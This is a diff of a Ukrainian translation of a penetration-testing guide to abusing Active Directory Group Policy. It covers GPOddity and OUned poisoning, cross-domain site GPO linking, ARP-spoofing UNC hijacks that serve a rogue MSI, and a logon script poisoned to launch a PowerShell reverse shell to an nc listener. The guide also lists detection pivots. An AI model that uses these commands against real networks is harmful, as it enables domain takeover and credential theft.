+Перевіривши заплановані завдання для певної GPO, наприклад `Misconfigured Policy`, можна підтвердити додавання таких завдань, як `evilTask`. Ці завдання створюються за допомогою скриптів або інструментів командного рядка, призначених для зміни поведінки системи чи підвищення привілеїв.
 
-Структура завдання, наведена у файлі конфігурації XML, створеному за допомогою `New-GPOImmediateTask`, описує параметри запланованого завдання, зокрема команду для виконання та тригери. Цей файл показує, як заплановані завдання визначаються та керуються в межах GPO, і дає змогу виконувати довільні команди або скрипти під час застосування політики.
+Структура завдання, показана у файлі конфігурації XML, створеному командою `New-GPOImmediateTask`, визначає параметри запланованого завдання, зокрема команду для виконання та її тригери. Цей файл показує, як заплановані завдання визначаються та керуються в межах GPO, і дає змогу виконувати довільні команди або скрипти в межах застосування політики.
 
-### Користувачі та групи
+### <span class="translation-source-anchor" id="users-and-groups"></span>Користувачі та групи
 
-GPO також дають змогу змінювати членство користувачів і груп у цільових системах. Безпосередньо редагуючи файли політик Users and Groups, зловмисники можуть додавати користувачів до привілейованих груп, наприклад до локальної групи `administrators`. Це можливо завдяки делегуванню дозволів на керування GPO, що дає змогу змінювати файли політик, додаючи користувачів або змінюючи членство в групах.
+GPO також дають змогу змінювати членство користувачів і груп у цільових системах. Безпосередньо редагуючи файли політик Users and Groups, зловмисники можуть додавати користувачів до привілейованих груп, як-от локальної групи `administrators`. Це можливо завдяки делегуванню дозволів на керування GPO, що дає змогу змінювати файли політик і додавати нових користувачів або змінювати членство в групах.
 
-У файлі конфігурації XML для Users and Groups описано, як застосовуються ці зміни. Додаючи записи до цього файлу, можна надати певним користувачам підвищені привілеї в усіх системах, на які поширюється дія політики. Цей метод забезпечує прямий шлях до підвищення привілеїв через маніпуляції з GPO.
+У XML-файлі конфігурації Users and Groups описано, як застосовуються ці зміни. Додавши до нього записи, можна надати певним користувачам підвищені привілеї в усіх заторкнутих системах. Цей метод дає змогу безпосередньо підвищити привілеї шляхом маніпуляцій із GPO.
 
-Для параметрів безпеки, як-от членство в локальних групах і права користувачів, також перевірте застосований шаблон GPO за шляхом `Machine\Microsoft\Windows NT\SecEdit\GptTmpl.inf` і ACL каталогу `SecEdit`. Доступний для запису каталог або файл — це привід для перевірки: чи визначають фактичний доступ до спільного ресурсу SYSVOL, заборонні та успадковані ACL, дозволи контейнера Group Policy, область дії політики й оновлення на клієнті, чи набуде зміна чинності. Саме членство в групі з назвою «GPO Managers» не підтверджує наявності прав на редагування. [Microsoft описує шлях до цього шаблону та розділення між контейнером Group Policy і шаблоном.](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-gpsb/a600273b-75fc-4ce7-a1a3-ae221e102e91)
+Для параметрів безпеки, як-от членство в локальних групах і права користувачів, також перевірте застосований шаблон GPO за шляхом `Machine\Microsoft\Windows NT\SecEdit\GptTmpl.inf` і ACL каталогу `SecEdit`. Каталог або файл із доступом на запис — це привід для подальшої перевірки: можливість фактичного внесення змін залежить від ефективного доступу до спільного ресурсу SYSVOL, заборон і успадкованих ACL, дозволів контейнера групової політики, області дії політики та її оновлення на клієнті. Саме лише членство в групі з назвою «GPO Managers» не підтверджує наявності прав на редагування. [У документації Microsoft описано цей шлях до шаблону та розділення контейнера групової політики й шаблону.](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-gpsb/a600273b-75fc-4ce7-a1a3-ae221e102e91)
 
-Також можна розглянути додаткові методи виконання коду або підтримання persistence, наприклад використання скриптів входу й виходу із системи, зміну ключів реєстру для autoruns, встановлення програмного забезпечення через файли .msi або редагування конфігурацій служб. Ці техніки дають різні способи зберегти доступ і контролювати цільові системи, зловживаючи GPO.
+Крім того, можна розглянути й інші методи виконання коду або збереження присутності в системі, як-от використання сценаріїв входу/виходу, зміна ключів реєстру для автоматичного запуску, встановлення програмного забезпечення з файлів .msi або редагування конфігурацій служб. Ці методи дають змогу різними способами зберігати доступ і контролювати цільові системи, зловживаючи GPO.
 
-### Перенаправлення отримання GPC/GPT на автентифіковані шахрайські служби
+### <span class="translation-source-anchor" id="redirecting-gpcgpt-retrieval-to-authenticated-rogue-services"></span>Перенаправлення отримання GPC/GPT на автентифіковані шахрайські служби
 
-GPO складається з LDAP-об’єкта **Group Policy Container (GPC)** з метаданими та розміщеного на SMB-ресурсі **Group Policy Template (GPT)** із файлами політики. Під час оновлення клієнт переходить за `gPLink` контейнера, зчитує відповідний GPC і його `gPCFileSysPath`, а потім завантажує GPT із цього UNC-шляху. Отже, доступ на запис до самого GPC або до `gPLink` OU, Site чи Domain можна використати для запуску обробки політик із привілеями.<sup>[[12]](#references)[[13]](#references)[[14]](#references)[[15]](#references)</sup>
+GPO складається з контейнера групової політики **(GPC)** в LDAP, що містить метадані, і шаблону групової політики **(GPT)** із файлами політик, розміщеними на SMB. Під час оновлення клієнт переходить за `gPLink` контейнера, зчитує вказаний GPC і його `gPCFileSysPath`, а потім завантажує GPT із цього шляху UNC. Отже, доступ на запис до самого GPC або до `gPLink` підрозділу OU, сайту чи домену можна використати для виконання політик із привілеями.<sup>[[12]](#references)[[13]](#references)[[14]](#references)[[15]](#references)</sup>
 
-#### Отруєння `gPCFileSysPath` за допомогою GPOddity
+#### <span class="translation-source-anchor" id="gpcfilesyspath-poisoning-with-gpoddity"></span>Отруєння `gPCFileSysPath` за допомогою GPOddity
 
-Якщо контрольований суб’єкт може записувати дані до цільового GPC (безпосередньо або через **NTLM relay до LDAP**), замініть `gPCFileSysPath` на UNC-шлях, розміщений зловмисником. [GPOddity](https://github.com/synacktiv/GPOddity) автоматизує зміну LDAP і розміщує шкідливий GPT із файлами політик на основі модулів або Immediate Task, яке клієнт Group Policy виконує від імені `NT AUTHORITY\SYSTEM`.<sup>[[12]](#references)[[15]](#references)[[16]](#references)</sup>
+Якщо контрольований суб’єкт може записувати в цільовий GPC (безпосередньо або через **NTLM-ретрансляцію до LDAP**), замініть `gPCFileSysPath` на шлях UNC, розміщений на сервері зловмисника. [GPOddity](https://github.com/synacktiv/GPOddity) автоматизує зміну в LDAP і надає шкідливий GPT із файлами політик на основі модулів або негайним завданням, яке клієнт групової політики виконує від імені `NT AUTHORITY\SYSTEM`.<sup>[[12]](#references)[[15]](#references)[[16]](#references)</sup>
 
-Анонімного SMB-ресурсу або ресурсу, що не залежить від облікових даних, недостатньо для сучасних клієнтів Windows: SMB Secure Negotiate вимагає підтвердження успішної автентифікації, тож шахрайська служба має перевірити доменну ідентичність, отримати ключ сеансу SMB і належним чином підписувати відповіді. У режимі embedded налаштуйте GPOddity за допомогою контрольованого облікового запису комп’ютера та його ключа служби, а потім виберіть корисне навантаження для комп’ютера або користувача в розділі `[COMMANDS]`.<sup>[[15]](#references)[[16]](#references)</sup>
+Анонімного SMB-ресурсу або ресурсу, що не перевіряє облікові дані, недостатньо для сучасних клієнтів Windows: SMB Secure Negotiate вимагає підтвердження успішної автентифікації, тож шахрайська служба має перевірити доменне посвідчення, обчислити ключ сеансу SMB і правильно підписувати відповіді. У вбудованому режимі налаштуйте GPOddity за допомогою контрольованого облікового запису комп’ютера та його ключа служби, а потім виберіть корисне навантаження для комп’ютера або користувача в розділі `[COMMANDS]`.<sup>[[15]](#references)[[16]](#references)</sup>
 
 ```ini
 [SMB]
@@ -299,44 +299,60 @@ smb-iface=eth0
 python3 gpoddity.py --config config.ini -v
 ```
 
-**Граничний випадок GPO для користувачів:** після MS16-072 Windows і далі створює дві SMB2-сесії в межах **одного TCP-з’єднання**: сесія користувача читає `GPT.INI`, а потім сесія облікового запису комп’ютера читає ефективну конфігурацію, як-от `ScheduledTasks.xml`. Тому шахрайський сервер має індексувати стан автентифікації, ключі сесій і ключі підпису за `SessionId` SMB2, а не лише за сокетом. Форк Scapy, вбудований у GPOddity/OUned, реалізує це через `SMBStreamSocketMultiplexing` і `SMBServer` з підтримкою мультиплексування; односесійні сервери Impacket/Scapy інакше повторно використовують неправильний стан підпису та не працюють із користувацькими політиками.<sup>[[15]](#references)</sup>
+**Особливий випадок із GPO користувача:** після MS16-072 Windows і далі створює два сеанси SMB2 у **тому самому TCP-з’єднанні**: сеанс користувача зчитує `GPT.INI`, а потім сеанс облікового запису комп’ютера зчитує ефективну конфігурацію, наприклад `ScheduledTasks.xml`. Тому шахрайський сервер має індексувати стан автентифікації, ключі сеансу та ключі підпису за `SessionId` протоколу SMB2, а не лише за сокетом. Вбудована в GPOddity/OUned версія Scapy реалізує це за допомогою `SMBStreamSocketMultiplexing` і серверного компонента `SMBServer`, що підтримує мультиплексування; сервери Impacket/Scapy з одним сеансом натомість повторно використовують неправильний стан підпису й не працюють із політиками користувачів.<sup>[[15]](#references)</sup>
 
-#### Отруєння `gPLink` за допомогою OUned
+#### <span class="translation-source-anchor" id="gplink-poisoning-with-ouned"></span>Отруєння `gPLink` за допомогою OUned
 
-Маючи `WriteGPLink`, `GenericWrite` або еквівалентний контроль над OU, Site чи Domain, зловмисник може додати посилання, GPC DN якого обслуговується контрольованим зловмисником LDAP-хостом. Цей примітив уперше представив Petros Koutroumpis; [OUned](https://github.com/synacktiv/OUned) автоматизує LDAP-запис і ланцюжок зі шкідливими GPC/GPT.<sup>[[13]](#references)[[14]](#references)[[17]](#references)</sup>
+Маючи `WriteGPLink`, `GenericWrite` або рівнозначний контроль над OU, сайтом чи доменом, зловмисник може додати посилання на GPC DN, що обслуговується контрольованим зловмисником LDAP-вузлом. Цей метод уперше представив Петрос Кутрумпіс; [OUned](https://github.com/synacktiv/OUned) автоматизує запис у LDAP і ланцюжок зі шкідливими GPC/GPT.<sup>[[13]](#references)[[14]](#references)[[17]](#references)</sup>
 
 ```text
 [LDAP://cn={7B7D6B23-26F8-4E4B-AF23-F9B9005167F6},cn=policies,cn=system,DC=attacker,DC=corp,DC=com;0]
 ```
 
-Спершу жертва автентифікується на підробленому LDAP-сервісі й отримує GPC, у якого `gPCFileSysPath` вказує на підроблений SMB-сервіс; потім вона автентифікується на SMB і застосовує наданий GPT. Тому OUned потрібен обліковий запис із LDAP SPN, обліковий запис комп’ютера з HOST SPN для SMB (той самий обліковий запис комп’ютера може задовольнити обидві вимоги), а також DNS-резолюція або зворотне переспрямування, що скеровує порти 389 і 445 на хост оператора.<sup>[[15]](#references)[[17]](#references)</sup>
+Жертва спочатку автентифікується на шахрайському LDAP-сервісі й отримує GPC, у якому `gPCFileSysPath` вказує на шахрайський SMB-сервіс; потім вона автентифікується на SMB і застосовує наданий GPT. Отже, OUned потрібен обліковий запис із LDAP SPN, обліковий запис комп’ютера з HOST SPN для SMB (той самий обліковий запис комп’ютера може відповідати обом вимогам), а також DNS-резолюція або зворотне перенаправлення, що спрямовує порти 389 і 445 на хост оператора.<sup>[[15]](#references)[[17]](#references)</sup>
 
 ```bash
 python3 OUned.py --config config.ini -v
 ```
 
-Вбудований LDAP-сервер Scapy в OUned перевіряє Kerberos/SPNEGO за допомогою справжнього ключа контрольованої служби та надає довільні дані GPC із JSON. Порожній ключ JSON моделює rootDSE, префікси `base64:` позначають двійкові значення, а сервер підтримує операції add/delete/modify/search і пошук типів `BASE`, `LEVEL` та `SUBTREE`; він може домовлятися про відсутність захисту, цілісність або конфіденційність. Завдяки цьому службу можна повторно використовувати, якщо інший компонент Windows переходить за контрольованим зловмисником посиланням LDAP, але вимагає автентифікований LDAP.<sup>[[15]](#references)</sup>
+Вбудований LDAP-сервер Scapy в OUned перевіряє Kerberos/SPNEGO за допомогою справжнього ключа контрольованої служби й надає довільні дані GPC із JSON. Порожній ключ JSON моделює rootDSE, префікси `base64:` позначають двійкові значення, а сервер підтримує операції add/delete/modify/search і пошук `BASE`, `LEVEL` та `SUBTREE`; він може узгодити відсутність захисту, цілісність або конфіденційність. Завдяки цьому сервіс можна повторно використовувати, коли інший компонент Windows переходить за контрольованим зловмисником посиланням LDAP, але вимагає автентифікованого LDAP.<sup>[[15]](#references)</sup>
 
-Не слід вважати, що синхронізація пароля облікового запису з фіктивним доменом відтворить усі ключі Kerberos: RC4 виводиться з пароля, тоді як AES string-to-key також використовує сіль, утворену з імені хоста/домену принципала. Передавання фактичного AES-ключа облікового запису в `KerberosSSP` дозволяє не примушувати RC4 за допомогою виявлюваної зміни `msDS-SupportedEncryptionTypes`, доступного для самостійного запису облікового запису комп’ютера.<sup>[[15]](#references)</sup>
+Не вважайте, що синхронізація пароля облікового запису з фіктивним доменом відтворює всі ключі Kerberos: RC4 обчислюється з пароля, тоді як AES string-to-key також використовує сіль, похідну від імені хоста/домену суб’єкта. Передавання фактичного ключа AES облікового запису до `KerberosSSP` дає змогу уникнути примусового використання RC4, яке вимагало б виявної зміни самостійно записуваного атрибута облікового запису комп’ютера `msDS-SupportedEncryptionTypes`.<sup>[[15]](#references)</sup>
 
-#### Точки виявлення
+#### <span class="translation-source-anchor" id="detection-pivots"></span>Орієнтири для виявлення
 
-Зіставляйте зміни `gPCFileSysPath` або `gPLink` зі змінами версій GPO та новими XML-файлами Immediate/Scheduled Task. Перевіряйте посилання на неочікувані контексти імен, UNC-хости поза затвердженим набором DC/SYSVOL, DNS-записи, що перенаправляють імена облікових записів комп’ютерів, квитки служб LDAP/CIFS для незвичних облікових записів комп’ютерів, а також зміни `msDS-SupportedEncryptionTypes`, які вмикають RC4.<sup>[[15]](#references)</sup>
+Пов’язуйте зміни `gPCFileSysPath` або `gPLink` зі змінами версій GPO та появою XML-файлів Immediate/Scheduled Task. Розслідуйте посилання на неочікувані контексти іменування, UNC-хости поза затвердженим набором DC/SYSVOL, DNS-записи, що перенаправляють імена облікових записів комп’ютерів, квитки служб LDAP/CIFS для незвичних облікових записів комп’ютерів, а також зміни `msDS-SupportedEncryptionTypes`, що вмикають RC4.<sup>[[15]](#references)</sup>
 
-### WriteGPLink + перехоплення UNC-шляху (ARP spoofing)
+### <span class="translation-source-anchor" id="cross-domain-site-gpo-linking-from-a-child-dc"></span>Зв’язування GPO сайту між доменами з дочірнього DC
 
-`WriteGPLink` для OU/домену дає змогу змінити атрибут `gPLink` цільового контейнера та **примусово застосувати наявний GPO**, не редагуючи сам GPO. Це стає цікавим, коли зв’язаний GPO вже посилається на віддалений вміст через **UNC-шляхи** (`\\HOST\share\...`), оскільки автентифіковані користувачі можуть читати **SYSVOL** і шукати придатні для повторного використання політики офлайн.<sup>[[11]](#references)</sup>
+Об’єкти сайтів AD зберігаються в контексті іменування Configuration на рівні всього лісу, а не в OU домену. Якщо ви контролюєте **SYSTEM на доступному для запису DC дочірнього домену**, ви можете записати `gPLink` сайту через локальну репліку Configuration цього DC. Тоді GPO, розміщений у дочірньому домені, може охопити комп’ютери в інших доменах, що належать до цього сайту, зокрема DC кореневого домену. Для цього не потрібно інжектувати SID через довірчі відносини. Це відрізняється від наявності делегованого ACE `WriteGPLink` на сайті: одного лише токена адміністратора дочірнього домену недостатньо для потрібного контексту безпеки.<sup>[[19]](#references)[[20]](#references)</sup>
 
-Загальний алгоритм:
+Визначте сайт цільового DC за допомогою `Get-ADDomainController -Filter * -Server root.example | Select-Object HostName,Site`.<sup>[[23]](#references)</sup> Підготуйте GPO дочірнього домену з дією на **рівні комп’ютера** , наприклад завданням Immediate Task, описаним [вище](#abuse-gpo---new-gpoimmediatetask). GroupPolicyBackdoor може додати завдання з фільтром за іменем комп’ютера, обмеживши перелік хостів сайту, на яких воно запускатиметься.<sup>[[20]](#references)[[22]](#references)</sup> Переконайтеся, що цільовий комп’ютер має права **Читання** та **Застосування групової політики** для GPO дочірнього домену й може отримати доступ до його GPC/GPT через LDAP і SMB.<sup>[[20]](#references)[[24]](#references)</sup>
 
-1. Використайте BloodHound, щоб знайти принципала з `WriteGPLink` для OU та перерахувати комп’ютери/користувачів у цій OU.
-2. Створіть копію `SYSVOL` лише для читання та проаналізуйте GPO, шукаючи **Software Installation**, **зіставлення дисків** (`Drives.xml`) і **скрипти входу/запуску**, що містять посилання на UNC-шляхи.
-3. Віддавайте перевагу політикам із посиланнями на **безпосереднє ім’я хоста** (наприклад, `\\DC02\share\pkg.msi`), а не на шляхи DFS/простору імен домену, оскільки шляхи на основі імені хоста легше перенаправити за допомогою L2 spoofing.
-4. Додайте GUID вибраного GPO до `gPLink` цільової OU, щоб жертва обробила цю вже наявну політику.
-5. У тому самому широкомовному сегменті виконайте ARP spoofing UNC-хоста та прив’яжіть його IP локально (`ip addr add <target_ip>/32 dev <iface>`), щоб SMB-трафік жертви надходив на ваш хост.
-6. Надайте очікуваний шлях/ім’я файлу через SMB-сервер зловмисника (наприклад, `smbserver.py`) і дочекайтеся звичайної обробки політики.
+У командній оболонці, запущеній від імені SYSTEM **на дочірньому DC**, передайте `New-GPLink` цей самий DC за допомогою параметра `-Server`. Без цього перевизначення командлет може звернутися до іншого DC, де локальний SID SYSTEM дочірнього DC не надає права на запис у сайт. Укажіть `-Domain`, щоб командлет знаходив GPO у дочірньому домені.<sup>[[19]](#references)[[21]](#references)</sup>
 
-Приклад збору `SYSVOL` і зіставлення GPO:
+```powershell
+$siteDN = 'CN=Default-First-Site-Name,CN=Sites,CN=Configuration,DC=root,DC=example'
+New-GPLink -Name 'Controlled-Child-GPO' -Target $siteDN -Domain child.root.example -Server child-dc.child.root.example
+Get-ADObject -Identity $siteDN -Server child-dc.child.root.example -Properties gPLink | Select-Object -ExpandProperty gPLink
+```
+
+Дочекайтеся реплікації розділу Configuration і оновлення політики, а потім перевірте **результуючу політику на цільовому DC**, а не лише значення `gPLink`. Шлях не спрацює, якщо ціль не має доступу до GPO дочірнього домену або відфільтрована. Щоб дізнатися більше про контекст межі довіри, див. [підвищення привілеїв у лісі доменів](../#exploit-writeable-configuration-nc).<sup>[[19]](#references)[[20]](#references)</sup>
+
+### <span class="translation-source-anchor" id="writegplink--unc-path-hijacking-arp-spoofing"></span>WriteGPLink + перехоплення UNC-шляху (ARP-спуфінг)
+
+Наявність `WriteGPLink` для OU/домену дає змогу змінити атрибут `gPLink` цільового контейнера й **примусово застосувати наявну GPO** , не редагуючи саму GPO. Це стає цікавим, коли зв’язана GPO вже посилається на віддалений вміст через **UNC-шляхи** (`\\HOST\share\...`), оскільки автентифіковані користувачі можуть читати **SYSVOL** і шукати в ньому політики, які можна повторно використати.<sup>[[11]](#references)</sup>
+
+Загальна послідовність дій:
+
+1. За допомогою BloodHound знайдіть суб’єкт із правом `WriteGPLink` для OU та перелічіть комп’ютери й користувачів у цій OU.
+2. Створіть копію `SYSVOL` лише для читання й проаналізуйте GPO у пошуках **встановлення програмного забезпечення**, **зіставлень дисків** (`Drives.xml`) та **скриптів входу/запуску** , що містять UNC-шляхи.
+3. Надавайте перевагу політикам, які вказують на **безпосереднє ім’я хоста** (наприклад, `\\DC02\share\pkg.msi`), а не на шляхи DFS/простору імен домену, оскільки шляхи з іменем хоста легше перенаправити за допомогою спуфінгу L2.
+4. Додайте GUID вибраної GPO до `gPLink` цільової OU, щоб комп’ютер-жертва обробив цю вже наявну політику.
+5. У тому самому широкомовному домені виконайте ARP-спуфінг хоста UNC-шляху й прив’яжіть його IP-адресу локально (`ip addr add <target_ip>/32 dev <iface>`), щоб SMB-трафік жертви надходив на ваш хост.
+6. Надайте очікуваний шлях/ім’я файлу через SMB-сервер зловмисника (наприклад, `smbserver.py`) і зачекайте на звичайне застосування політик.
+
+Приклад збору даних із `SYSVOL` і зіставлення GPO:
 
 ```bash
 mkdir -p /mnt/$DOMAIN/SYSVOL/
@@ -347,23 +363,23 @@ python3 parse_sysvol.py drives -s <SYSVOL> -b <BloodHound_Folder>
 python3 parse_sysvol.py scripts -s <SYSVOL> -b <BloodHound_Folder>
 ```
 
-Зв’яжіть наявний GPO із цільовим OU:
+Зв’яжіть наявну GPO із цільовою OU:
 
 ```bash
 python3 link_gpo.py -u <user> -p '<pass>' -d <domain> -dc-ip <dc_ip> \
   --gpo-guid '{<gpo-guid>}' --target-ou "OU=<TargetOU>,DC=<domain>,DC=<tld>"
 ```
 
-#### Software Installation UNC hijack -> SYSTEM
+#### <span class="translation-source-anchor" id="software-installation-unc-hijack---system"></span>Перехоплення UNC-шляху встановлення програмного забезпечення → SYSTEM
 
-Якщо пов’язана GPO розгортає MSI з UNC-шляху, клієнт завантажить його під час **запуску комп’ютера** та встановить від імені **`NT AUTHORITY\SYSTEM`**. Підмінивши вказаний хост і розмістивши шкідливий MSI за **тим самим спільним ресурсом/шляхом/іменем**, можна перетворити `WriteGPLink` на виконання коду з правами SYSTEM **без змін у SYSVOL**.
+Якщо зв’язана GPO розгортає MSI через UNC-шлях, клієнт завантажить його під час **запуску комп’ютера** й установлюватиме від імені **`NT AUTHORITY\SYSTEM`**. Підмінивши вказаний хост і надавши шкідливий MSI за **тим самим спільним ресурсом/шляхом/іменем**, можна перетворити `WriteGPLink` на виконання коду з правами SYSTEM **без зміни SYSVOL**.
 
 Важливі обмеження:
 
-- **Час має значення**: нове посилання з’явиться під час оновлення політики (зазвичай приблизно через 90 хвилин), але **Software Installation** зазвичай спрацьовує під час **перезавантаження**.
-- Windows Installer зазвичай відстежує розгортання за допомогою **`ProductCode`** пакета. Якщо продукт уже встановлений, розгортання можуть пропустити.
-- Щоб інсталятор не відхилив пакет, пропатчте шахрайський MSI так, щоб його **`ProductCode`** і **`PackageCode`** збігалися з кодами легітимного пакета, якого очікує GPO.
-- Старі файли оголошень `.aas` можуть залишатися в `SYSVOL`, тому перед використанням перевірте, чи розгортання досі виглядає активним.
+- **Важливий час**: нове посилання буде виявлено під час оновлення політик (зазвичай приблизно через 90 хвилин), але **встановлення програмного забезпечення** зазвичай запускається після **перезавантаження**.
+- Windows Installer зазвичай відстежує розгортання за допомогою **`ProductCode`** пакета. Якщо продукт уже встановлено, розгортання може бути пропущено.
+- Щоб інсталятор не відхилив пакет, змініть підроблений MSI так, щоб його **`ProductCode`** і **`PackageCode`** збігалися з даними легітимного пакета, на який очікує GPO.
+- Старі файли оголошень `.aas` можуть залишатися в `SYSVOL`, тож перед використанням перевірте, чи розгортання досі активне.
 
 ```bash
 ip addr add <unc_host_ip>/32 dev <iface>
@@ -371,38 +387,38 @@ arpspoof-ng -i <iface> -t <victim1>,<victim2> -s <unc_host_ip>
 smbserver.py <share> ./payloads -smb2support --interface-address <unc_host_ip> -debug -ts
 ```
 
-#### Drive-map UNC hijack -> захоплення NetNTLM / ретрансляція WebDAV
+#### <span class="translation-source-anchor" id="drive-map-unc-hijack---ntlm-capture--webdav-relay"></span>Перехоплення UNC-шляху зіставленого диска → перехоплення NTLM / ретрансляція WebDAV
 
-Зіставлення дисків GPP у `Drives.xml` змушують користувачів автентифікуватися на налаштованому UNC-шляху під час входу в систему або повторного підключення. Якщо підмінити вказаний хост, можна перехопити **NetNTLMv2**. Якщо навмисно спричинити збій SMB, Windows може повторити спробу через **WebDAV**, передавши **NTLM через HTTP**. Це значно полегшує ретрансляцію до **LDAP(S)**, **AD CS** або **SMB**.
+Зіставлення дисків GPP у `Drives.xml` змушують користувачів проходити автентифікацію на налаштованому UNC-шляху під час входу або повторного підключення. Якщо підмінити вказаний хост, можна перехопити **NetNTLMv2**. Якщо навмисно спричинити збій SMB, Windows може повторити спробу через **WebDAV**, надіславши **NTLM через HTTP**, що значно спрощує ретрансляцію до **LDAP(S)**, **AD CS** або **SMB**.
 
-#### Logon/startup script UNC hijack
+#### <span class="translation-source-anchor" id="logonstartup-script-unc-hijack"></span>Перехоплення UNC-шляху сценарію входу/завантаження
 
-Той самий підхід застосовується до скриптів, розміщених на UNC-шляху, які виявлено в `SYSVOL`:
+Той самий підхід застосовується до сценаріїв на UNC-шляхах, виявлених у `SYSVOL`:
 
-- **Logon scripts** зазвичай виконуються в контексті **користувача**.
-- **Startup scripts** зазвичай виконуються в контексті **комп’ютера / SYSTEM**.
+- **Сценарії входу** зазвичай виконуються в контексті **користувача** .
+- **Сценарії запуску** зазвичай виконуються в контексті **комп’ютера / SYSTEM** .
 
-Якщо шлях до скрипта вказує на хост із можливістю підміни, перенаправте UNC-хост і надайте змінений вміст скрипта з очікуваного розташування.
+Якщо шлях до сценарію вказує на хост із підмінюваним ім’ям, перенаправте UNC-хост і розмістіть підмінений вміст сценарію в очікуваному місці.
 
-## Отруєння скриптів входу SYSVOL/NETLOGON
+## <span class="translation-source-anchor" id="sysvolnetlogon-logon-script-poisoning"></span>Отруєння сценаріїв входу SYSVOL/NETLOGON
 
-Шляхи з правом на запис у `\\<dc>\SYSVOL\<domain>\scripts\` або `\\<dc>\NETLOGON\` дають змогу змінювати скрипти входу, які запускаються під час входу користувача через GPO. Це забезпечує виконання коду в контексті безпеки користувачів, які входять у систему.
+Доступні для запису шляхи в `\\<dc>\SYSVOL\<domain>\scripts\` або `\\<dc>\NETLOGON\` дають змогу змінювати сценарії входу, що виконуються під час входу користувача через GPO. Це забезпечує виконання коду в контексті безпеки користувачів, які входять у систему.
 
-### Пошук скриптів входу
-- Перевірте атрибути користувачів на наявність налаштованого скрипта входу:
+### <span class="translation-source-anchor" id="locate-logon-scripts"></span>Знайдіть сценарії входу
+- Перевірте атрибути користувачів на наявність налаштованого сценарію входу:
 
 ```powershell
 Get-DomainUser -Identity <user> -Properties scriptPath, scriptpath
 ```
 
-- Проскануйте спільні ресурси домену, щоб виявити ярлики або посилання на скрипти:
+- Проскануйте спільні ресурси домену, щоб виявити ярлики або посилання на сценарії:
 
 ```bash
 # NetExec spider (authenticated)
 netexec smb <dc_fqdn> -u <user> -p <pass> -M spider_plus
 ```
 
-- Аналізуйте файли `.lnk`, щоб визначати цілі, що вказують на SYSVOL/NETLOGON (корисний прийом DFIR і для зловмисників без прямого доступу до GPO):
+- Розберіть файли `.lnk`, щоб визначити цілі, що вказують у SYSVOL/NETLOGON (корисний прийом для DFIR, а також для зловмисників без прямого доступу до GPO):
 
 ```bash
 # LnkParse3
@@ -411,10 +427,10 @@ lnkparse login.vbs.lnk
 # C:\Windows\SYSVOL\sysvol\<domain>\scripts\login.vbs
 ```
 
-- BloodHound відображає атрибут `scriptPath` об’єкта користувача, що вказує на logon script, якщо він заданий. Logon scripts, налаштовані через GPO, є окремим посиланням на політику, тому також перевірте відповідну GPO.
+- BloodHound показує атрибут сценарію входу `scriptPath` об’єкта користувача, якщо він наявний. Сценарії входу, налаштовані через GPO, є окремим посиланням на політику, тому також перевірте відповідну GPO.
 
-### Перевірте доступ на запис (не довіряйте перелікам спільних ресурсів)
-Автоматизовані інструменти можуть показувати SYSVOL/NETLOGON як доступні лише для читання, навіть якщо для конкретного скрипту задано інший NTFS ACL. Спершу перевірте цей файл і його батьківський каталог без внесення змін; відповідні Allow ACEs залишаються можливими кандидатами, оскільки важливі ефективні дозволи SMB і NTFS, Deny ACEs та поточний токен:
+### <span class="translation-source-anchor" id="validate-write-access-dont-trust-share-listings"></span>Перевірте доступ на запис (не покладайтеся на список спільних ресурсів)
+Автоматизовані інструменти можуть показувати SYSVOL/NETLOGON як доступні лише для читання, навіть якщо конкретний сценарій має інший NTFS ACL. Спершу лише перегляньте цей файл і його батьківський каталог; відповідні ACE типу Allow залишаються можливими, оскільки важливі ефективні права доступу SMB і NTFS, ACE типу Deny та поточний токен:
 
 ```powershell
 Get-Acl -LiteralPath '\\dc.example.test\SYSVOL\example.test\scripts\login.vbs' |
@@ -423,10 +439,10 @@ Get-Acl -LiteralPath '\\dc.example.test\SYSVOL\example.test\scripts' |
   Format-List Owner,AccessToString
 ```
 
-Тест авторизованого запису має бути цільовим і зворотним: створіть резервну копію оригінального скрипту та відновіть його після тесту. Не перезаписуйте робочий скрипт входу лише для перевірки доступу: успішний запис може виконатися під час наступного входу користувача.
+Авторизовану перевірку запису слід спрямувати на конкретний об’єкт і зробити з можливістю відкату, попередньо створивши резервну копію початкового сценарію для подальшого відновлення. Не перезаписуйте робочий сценарій входу лише для перевірки доступу: успішний запис може призвести до його виконання під час наступного входу користувача.
 
-### Отруєння скрипту входу VBScript для RCE
-Додайте команду, яка запускає PowerShell reverse shell (згенеруйте його на revshells.com), і збережіть оригінальну логіку, щоб не порушити роботу бізнес-функцій:
+### <span class="translation-source-anchor" id="poison-a-vbscript-logon-script-for-rce"></span>Отруєння сценарію входу VBScript для RCE
+Додайте команду, що запускає зворотну оболонку PowerShell (згенеруйте її на revshells.com), і збережіть початкову логіку, щоб не порушити роботу системи:
 
 ```vb
 ' At top of login.vbs
@@ -438,14 +454,14 @@ MapNetworkShare "\\\\<dc_fqdn>\\apps", "V"
 MapNetworkShare "\\\\<dc_fqdn>\\docs", "L"
 ```
 
-Запустіть прослуховування на своєму хості й очікуйте на наступний інтерактивний вхід:
+Запустіть прослуховування на своєму хості й дочекайтеся наступного інтерактивного входу:
 
 ```bash
 rlwrap -cAr nc -lnvp 443
 ```
 
-Примітки:
-- Виконання відбувається з токеном користувача, від імені якого виконується журналювання (не SYSTEM). Область дії — посилання GPO (OU, сайт, домен), до якого застосовується цей скрипт.
+Notes:
+- Виконання відбувається з токеном користувача, який входить у систему (не SYSTEM). Область дії визначається зв’язком GPO (OU, сайт, домен), до якого застосовується цей сценарій.
 - Після використання відновіть початковий вміст і часові мітки.
 
 
@@ -453,19 +469,26 @@ rlwrap -cAr nc -lnvp 443
 
 - [1] [Зловживання ACL/ACE Active Directory](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/abusing-active-directory-acls-aces)
 - [2] [Привілейовані облікові записи та привілеї токенів](https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/privileged-accounts-and-token-privileges)
-- [3] [BloodHound 1.3 — оновлення шляхів атаки ACL](https://wald0.com/?p=112)
+- [3] [BloodHound 1.3 – оновлення шляхів атак ACL](https://wald0.com/?p=112)
 - [4] [Перелік ActiveDirectoryRights — Microsoft Learn](https://learn.microsoft.com/en-us/dotnet/api/system.directoryservices.activedirectoryrights?view=netframework-4.7.2)
